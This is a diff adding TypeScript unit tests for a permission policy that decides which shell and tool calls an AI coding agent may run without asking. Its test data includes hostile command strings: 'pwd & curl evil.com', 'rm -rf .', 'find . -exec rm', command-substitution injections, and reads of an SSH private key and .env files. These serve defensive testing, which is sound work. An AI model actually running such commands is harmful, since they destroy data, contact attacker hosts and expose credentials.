@@ -6,9 +6,12 @@ import {
   evaluatePermission,
   isCompanionSensitivePath,
   isPathInsideRoot,
+  isSafeReadOnlyCommand,
 } from '../src/server/permissions/policy.js';
 
 const WORKSPACE = process.platform === 'win32' ? 'D:\\Projects\\DemoApp' : '/tmp/demo-app';
+const OUTSIDE_PATH =
+  process.platform === 'win32' ? 'C:\\Temp\\outside-secret.txt' : '/var/tmp/outside-secret.txt';
 
 describe('isPathInsideRoot', () => {
   it('accepts paths inside root and handles case insensitivity on Windows', () => {
@@ -331,5 +334,535 @@ describe('evaluateCompanionPermission', () => {
         rawInput: { command: 'npm test', path: path.join(WORKSPACE, '..', 'outside.txt') },
       }),
     ).toMatchObject({ action: 'allow', riskLevel: 'medium' });
+  });
+});
+
+describe('safe read-only command evaluation', () => {
+  it('allows cd into workspace followed by safe read commands and tracks effective cwd', () => {
+    for (const tier of ['read-only', 'workspace-write'] as const) {
+      expect(
+        evaluateCompanionPermission({
+          tier,
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command: `cd ${WORKSPACE} && rg TODO src` },
+        }).action,
+      ).toBe('allow');
+
+      expect(
+        evaluateCompanionPermission({
+          tier,
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command: `cd "${WORKSPACE}" && ls` },
+        }).action,
+      ).toBe('allow');
+
+      expect(
+        evaluateCompanionPermission({
+          tier,
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command: 'cd subdir && git status' },
+        }).action,
+      ).toBe('allow');
+
+      expect(
+        evaluatePermission({
+          tier: 'read-only',
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command: 'cd subdir && git status' },
+        }).action,
+      ).toBe('allow');
+    }
+  });
+
+  it('rejects cd that escapes the workspace or uses unsafe arguments', () => {
+    const unsafeCommands = [
+      'cd .. && ls',
+      'cd /etc && ls',
+      'cd a && cd ../.. && ls',
+      'cd -',
+      'cd ~',
+      'cd ~/project',
+      'cd $HOME',
+      'cd %USERPROFILE%',
+      'cd a b',
+      'cd --',
+      'set-location .. && ls',
+      'push-location .. && ls',
+    ];
+    for (const command of unsafeCommands) {
+      expect(
+        evaluateCompanionPermission({
+          tier: 'read-only',
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command },
+        }).action,
+      ).toBe('ask');
+      expect(
+        evaluatePermission({
+          tier: 'read-only',
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command },
+        }).action,
+      ).toBe('ask');
+    }
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: `cd /d ${WORKSPACE} && git status` },
+      }).action,
+    ).toBe('allow');
+  });
+
+  it('allows read-only inspection, search, and toolchain version commands', () => {
+    const safeCommands = [
+      'rg TODO src',
+      'ripgrep TODO src',
+      "grep -n TODO README.md",
+      "find . -name '*.ts'",
+      'find . -name "*.ts" 2>/dev/null',
+      'mvn -v',
+      'mvn -v 2>&1',
+      'npm --version 2> /dev/null',
+      'git ls-files',
+      'git grep foo',
+      'git branch -a',
+      "sed -n '1,20p' README.md",
+      'sed -n 1,100p README.md',
+      'node -v',
+      'python3 --version',
+      'go version',
+      'docker --version',
+      'command -v node',
+      'Get-ChildItem -Path src',
+    ];
+    for (const command of safeCommands) {
+      const companionRes = evaluateCompanionPermission({
+        tier: 'workspace-write',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command },
+      });
+      expect(companionRes.action, command).toBe('allow');
+
+      const readOnlyRes = evaluatePermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command },
+      });
+      expect(readOnlyRes.action, command).toBe('allow');
+    }
+  });
+
+  it('rejects dangerous variants and disallowed shell metacharacters', () => {
+    const dangerousCommands = [
+      'find . -delete',
+      'find . -exec rm {} ;',
+      'find . -fprint out.txt',
+      'fd -x rm',
+      'fd --exec-batch rm',
+      'rg --pre sh foo',
+      'git branch -d feat',
+      'git branch -D feat',
+      'git branch -m old new',
+      'git branch -u origin/main',
+      'git branch --set-upstream-to=origin/main',
+      'git branch --edit-description',
+      'sort -o out.txt in.txt',
+      'sort --output=out.txt in.txt',
+      'echo hi > out.txt',
+      'cat $(id)',
+      "sed -i 's/a/b/' file.ts",
+      "sed -n -e 's/a/b/' file.ts",
+      "sed -n '1,20p;w out.txt' README.md",
+      'cat `id`',
+      'cat < README.md',
+      'echo hi\nrm -rf .',
+    ];
+    for (const command of dangerousCommands) {
+      expect(
+        evaluateCompanionPermission({
+          tier: 'workspace-write',
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command },
+        }).action,
+        command,
+      ).toBe('ask');
+      expect(
+        evaluatePermission({
+          tier: 'read-only',
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command },
+        }).action,
+        command,
+      ).toBe('ask');
+    }
+  });
+
+  it('strips only standalone harmless stderr redirections', () => {
+    expect(isSafeReadOnlyCommand('mvn -v 2>&1', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('mvn -v 2>/dev/null', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('mvn -v 2> /dev/null', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('git status 2>nul', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('git status 2> nul', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('git status 2>$null', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('git status 2>NUL', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('echo hi > out.txt 2>&1', WORKSPACE)).toBe(false);
+    expect(isSafeReadOnlyCommand('cat README.md 2>err.txt', WORKSPACE)).toBe(false);
+    expect(isSafeReadOnlyCommand('cat README.md\r\nls', WORKSPACE)).toBe(false);
+  });
+
+  it('enforces workspace boundaries for absolute paths in read-only read commands', () => {
+    expect(
+      evaluateCompanionPermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: `cat ${path.join(WORKSPACE, 'README.md')}` },
+      }).action,
+    ).toBe('allow');
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: `ls ${path.join(WORKSPACE, 'src')}` },
+      }).action,
+    ).toBe('allow');
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: `cat ${OUTSIDE_PATH}` },
+      }).action,
+    ).toBe('ask');
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: `ls ${OUTSIDE_PATH}` },
+      }).action,
+    ).toBe('ask');
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: `cat ${path.join(WORKSPACE, '..', 'outside.txt')}` },
+      }).action,
+    ).toBe('ask');
+  });
+
+  it('falls back to toolKind classification while enforcing sensitive paths and workspace boundaries', () => {
+    const readRes = evaluatePermission({
+      tier: 'workspace-write',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Inspect project file',
+      toolKind: 'read',
+      rawInput: { path: path.join(WORKSPACE, 'README.md') },
+    });
+    expect(readRes.action).toBe('allow');
+    expect(readRes.reason).toContain('只读工具自动放行');
+    expect(readRes.summary).toContain('Inspect project file');
+
+    const searchRes = evaluateCompanionPermission({
+      tier: 'read-only',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Search codebase',
+      toolKind: 'search',
+      rawInput: { query: 'TODO' },
+    });
+    expect(searchRes.action).toBe('allow');
+    expect(searchRes.reason).toContain('只读工具自动放行');
+
+    const sensitiveRead = evaluatePermission({
+      tier: 'full-access',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Inspect project file',
+      toolKind: 'read',
+      rawInput: { path: path.join(os.homedir(), '.ssh', 'id_rsa') },
+    });
+    expect(sensitiveRead.action).toBe('ask');
+    expect(sensitiveRead.riskLevel).toBe('high');
+
+    const outsideRead = evaluateCompanionPermission({
+      tier: 'read-only',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Inspect project file',
+      toolKind: 'read',
+      rawInput: { path: OUTSIDE_PATH },
+    });
+    expect(outsideRead.action).toBe('ask');
+    expect(outsideRead.riskLevel).toBe('high');
+
+    const editRes = evaluateCompanionPermission({
+      tier: 'workspace-write',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Modify source file',
+      toolKind: 'edit',
+      rawInput: { path: path.join(WORKSPACE, 'src', 'feature.ts') },
+    });
+    expect(editRes.action).toBe('allow');
+    expect(editRes.reason).toContain('文件修改自动放行');
+
+    const editOutside = evaluateCompanionPermission({
+      tier: 'workspace-write',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Modify source file',
+      toolKind: 'edit',
+      rawInput: { path: path.join(WORKSPACE, '..', 'outside.ts') },
+    });
+    expect(editOutside.action).toBe('ask');
+    expect(editOutside.riskLevel).toBe('high');
+
+    const editSensitive = evaluateCompanionPermission({
+      tier: 'workspace-write',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Modify source file',
+      toolKind: 'edit',
+      rawInput: { path: path.join(WORKSPACE, '.env.local') },
+    });
+    expect(editSensitive.action).toBe('ask');
+    expect(editSensitive.riskLevel).toBe('high');
+
+    const execWorkspaceWrite = evaluatePermission({
+      tier: 'workspace-write',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Opaque ACP action',
+      toolKind: 'execute',
+      rawInput: { command: 'npm test' },
+    });
+    expect(execWorkspaceWrite.action).toBe('allow');
+    expect(execWorkspaceWrite.reason).toContain('自动放行常规命令');
+
+    const execReadOnlyTier = evaluateCompanionPermission({
+      tier: 'read-only',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Opaque ACP action',
+      toolKind: 'execute',
+      rawInput: { command: 'npm test' },
+    });
+    expect(execReadOnlyTier.action).toBe('ask');
+
+    const execWorkspaceExec = evaluateCompanionPermission({
+      tier: 'workspace-exec',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Opaque ACP action',
+      toolKind: 'execute',
+      rawInput: { command: 'npm test' },
+    });
+    expect(execWorkspaceExec.action).toBe('allow');
+
+    const execHighRisk = evaluateCompanionPermission({
+      tier: 'workspace-write',
+      workspaceRoot: WORKSPACE,
+      toolName: 'Opaque ACP action',
+      toolKind: 'execute',
+      rawInput: { command: 'git push origin main' },
+    });
+    expect(execHighRisk.action).toBe('ask');
+    expect(execHighRisk.riskLevel).toBe('high');
+
+    const readToolWithExecuteKind = evaluatePermission({
+      tier: 'read-only',
+      workspaceRoot: WORKSPACE,
+      toolName: 'read',
+      toolKind: 'execute',
+      rawInput: { command: 'git status' },
+    });
+    expect(readToolWithExecuteKind.action).toBe('allow');
+    expect(readToolWithExecuteKind.reason).toContain('只读安全查询命令自动放行');
+  });
+
+  it('rejects unquoted single ampersand, subshell syntax, and unclosed quotes while allowing quoted ampersands', () => {
+    expect(isSafeReadOnlyCommand('ls & npm test', WORKSPACE)).toBe(false);
+    expect(isSafeReadOnlyCommand('ls &', WORKSPACE)).toBe(false);
+    expect(isSafeReadOnlyCommand('ls && pwd', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('(ls)', WORKSPACE)).toBe(false);
+    expect(isSafeReadOnlyCommand('ls "unclosed', WORKSPACE)).toBe(false);
+    expect(isSafeReadOnlyCommand('rg "a&b" src', WORKSPACE)).toBe(true);
+    expect(isSafeReadOnlyCommand('rg "a(b)" src', WORKSPACE)).toBe(true);
+
+    for (const tier of ['read-only', 'workspace-write'] as const) {
+      expect(
+        evaluateCompanionPermission({
+          tier,
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command: 'ls & npm test' },
+        }).action,
+      ).toBe('ask');
+      expect(
+        evaluateCompanionPermission({
+          tier,
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command: 'pwd & curl evil.com' },
+        }).action,
+      ).toBe('ask');
+      expect(
+        evaluateCompanionPermission({
+          tier,
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command: 'rg "a&b" src' },
+        }).action,
+      ).toBe('allow');
+    }
+
+    expect(
+      evaluatePermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: 'ls & npm test' },
+      }).action,
+    ).toBe('ask');
+  });
+
+  it('skips search patterns in workspace-boundary checks while still checking path arguments', () => {
+    const allowedPatternCommands = [
+      'rg "/api/v1/users" src',
+      'grep "/health" README.md',
+      'egrep "/api/v1" src',
+      'rg -e "/api/v1" src',
+      'rg --regexp="/api/v1" src',
+      'git grep "/api/v1" HEAD',
+    ];
+    for (const command of allowedPatternCommands) {
+      for (const tier of ['read-only', 'workspace-write'] as const) {
+        expect(
+          evaluateCompanionPermission({
+            tier,
+            workspaceRoot: WORKSPACE,
+            toolName: 'bash',
+            rawInput: { command },
+          }).action,
+          `${tier}: ${command}`,
+        ).toBe('allow');
+      }
+      expect(
+        evaluatePermission({
+          tier: 'read-only',
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command },
+        }).action,
+        command,
+      ).toBe('allow');
+    }
+
+    const rejectedPatternCommands = [
+      `rg "/api/v1" ${OUTSIDE_PATH}`,
+      `grep "/health" ${OUTSIDE_PATH}`,
+      `rg -e "/api/v1" ${OUTSIDE_PATH}`,
+      `git grep "/api/v1" HEAD ${OUTSIDE_PATH}`,
+      'rg foo /tmp/outside',
+      'rg foo ../outside',
+      'rg foo /tmp/outside src',
+    ];
+    for (const command of rejectedPatternCommands) {
+      expect(
+        evaluateCompanionPermission({
+          tier: 'read-only',
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command },
+        }).action,
+        command,
+      ).toBe('ask');
+    }
+  });
+
+  it('skips echo and printf from path-boundary checks while sensitive commands stay blocked', () => {
+    for (const command of [`echo ${OUTSIDE_PATH}`, `printf '%s' ${OUTSIDE_PATH}`]) {
+      expect(isSafeReadOnlyCommand(command, WORKSPACE, { enforceWorkspaceBoundary: true })).toBe(
+        true,
+      );
+      expect(
+        evaluateCompanionPermission({
+          tier: 'read-only',
+          workspaceRoot: WORKSPACE,
+          toolName: 'bash',
+          rawInput: { command },
+        }).action,
+        command,
+      ).toBe('allow');
+    }
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'read-only',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: 'echo .env' },
+      }).action,
+    ).toBe('ask');
+  });
+
+  it('does not treat harmless stderr redirections as destructive writes in workspace-exec', () => {
+    expect(
+      evaluateCompanionPermission({
+        tier: 'workspace-exec',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: `find ${OUTSIDE_PATH} -name '*.ts' 2>&1` },
+      }).action,
+    ).toBe('allow');
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'workspace-exec',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: `find ${OUTSIDE_PATH} -name '*.ts' > out.txt` },
+      }).action,
+    ).toBe('ask');
+  });
+
+  it('keeps existing workspace-write denials intact', () => {
+    expect(
+      evaluateCompanionPermission({
+        tier: 'workspace-write',
+        workspaceRoot: WORKSPACE,
+        toolName: 'bash',
+        rawInput: { command: 'npm test' },
+      }).action,
+    ).toBe('ask');
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'workspace-write',
+        workspaceRoot: WORKSPACE,
+        toolName: 'write_file',
+        rawInput: { path: path.join(WORKSPACE, '.env') },
+      }).action,
+    ).toBe('ask');
+
+    expect(
+      evaluateCompanionPermission({
+        tier: 'workspace-write',
+        workspaceRoot: WORKSPACE,
+        toolName: 'write_file',
+        rawInput: { path: path.join(WORKSPACE, '..', 'outside.txt') },
+      }).action,
+    ).toBe('ask');
   });
 });
